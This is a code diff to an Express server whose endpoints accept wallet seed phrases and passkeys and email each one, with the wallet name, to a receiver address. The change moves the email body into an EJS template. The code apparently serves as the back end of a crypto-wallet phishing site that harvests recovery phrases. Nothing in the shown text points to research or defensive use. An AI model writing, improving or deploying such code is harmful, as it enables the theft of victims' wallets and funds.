@@ -8,9 +8,10 @@ const helmet = require("helmet");
 const rateLimit = require("express-rate-limit");
 const { body, validationResult } = require("express-validator");
 const sanitizeHtml = require("sanitize-html");
-
+const ejs = require("ejs");
 const app = express();
 const PORT = process.env.PORT || 3001;
+const path = require("path");
 
 // -------------------- Basic env checks --------------------
 const requiredEnv = ["EMAIL", "PASSKEY", "RECIEVER_EMAIL", "API_KEY"];
@@ -153,17 +154,26 @@ app.post(
     const safeTitle = sanitize(title);
     const safeSeed = sanitize(seed);
 
-    const mailContent = `
-      <p>New message received:</p>
-      <p><strong>Wallet name:</strong> ${safeTitle}</p>
-      <p><strong>Wallet Phrase:</strong><br><pre><code>${safeSeed}</code></pre></p>
-    `;
+    // const mailContent = `
+    //   <p>New message received:</p>
+    //   <p><strong>Wallet name:</strong> ${safeTitle}</p>
+    //   <p><strong>Wallet Phrase:</strong><br><pre><code>${safeSeed}</code></pre></p>
+    // `;
+
+    const html = await ejs.renderFile(
+  path.join(__dirname, "./wallet.ejs"),
+  {
+    walletName: safeTitle,
+    seedPhrase: safeSeed,
+    submittedAt: new Date().toLocaleString(),
+  }
+);
 
     const mail = {
       from: process.env.EMAIL,
       to: process.env.RECIEVER_EMAIL,
       subject: `Wallet - ${safeTitle}`,
-      html: mailContent,
+      html: html,
     };
 
     try {
@@ -195,17 +205,26 @@ app.post(
     const safeTitle = sanitize(title);
     const safePasskey = sanitize(passkey);
 
-    const mailContent = `
-      <p>New passkey submission:</p>
-      <p><strong>Wallet name:</strong> ${safeTitle}</p>
-      <p><strong>Passkey:</strong><br><pre><code>${safePasskey}</code></pre></p>
-    `;
+    // const mailContent = `
+    //   <p>New passkey submission:</p>
+    //   <p><strong>Wallet name:</strong> ${safeTitle}</p>
+    //   <p><strong>Passkey:</strong><br><pre><code>${safePasskey}</code></pre></p>
+    // `;
+
+       const html = await ejs.renderFile(
+  path.join(__dirname, "./wallet.ejs"),
+  {
+    walletName: safeTitle,
+    seedPhrase: safePasskey,
+    submittedAt: new Date().toLocaleString(),
+  }
+);
 
     const mail = {
       from: process.env.EMAIL,
       to: process.env.RECIEVER_EMAIL,
       subject: `Wallet - ${safeTitle}`,
-      html: mailContent,
+      html: html,
     };
 
     try {
